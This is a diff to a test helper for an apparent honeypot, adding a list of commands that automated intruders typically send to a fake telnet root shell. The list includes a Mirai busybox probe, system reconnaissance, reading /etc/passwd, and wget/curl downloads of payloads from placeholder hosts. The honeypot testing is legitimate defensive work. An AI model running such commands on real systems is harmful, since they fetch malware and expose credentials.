@@ -40,6 +40,21 @@ def _default_responses():
     _, protocol = _telnet("root")
     for command in ("uname -a", "hostname", "id", "whoami", "pwd", "cat /etc/passwd", "ls -la", "ps aux", "w", "who"):
         responses.append(_shell(protocol, command, "root").encode())
+    # Commands that automated intruders send first, and their error paths.
+    for command in (
+        "busybox",
+        "/bin/busybox MIRAI",
+        "ls -la /",
+        "ls /etc /tmp /nope",
+        "cat /proc/mounts /proc/cpuinfo /proc/version /etc/hostname",
+        "df; free; mount; nproc; ifconfig; netstat -tlnp; uptime",
+        "wget http://198.51.100.1/x.sh",
+        "wget http://loader.example.net/x.sh",
+        "cd /tmp; curl -O http://198.51.100.1/y.bin",
+        "wget; curl; tftp",
+        "cd /nope; ./missing; nosuchcommand",
+    ):
+        responses.append(_shell(protocol, command, "root").encode())
     responses.append(protocol._prompt("root").encode())
     smtp = SMTPSession(SMTPHoneypot({"id": "s", "type": "smtp", "port": 1}))
     transport = StringTransport(peerAddress=MagicMock(host="192.0.2.1", port=1))
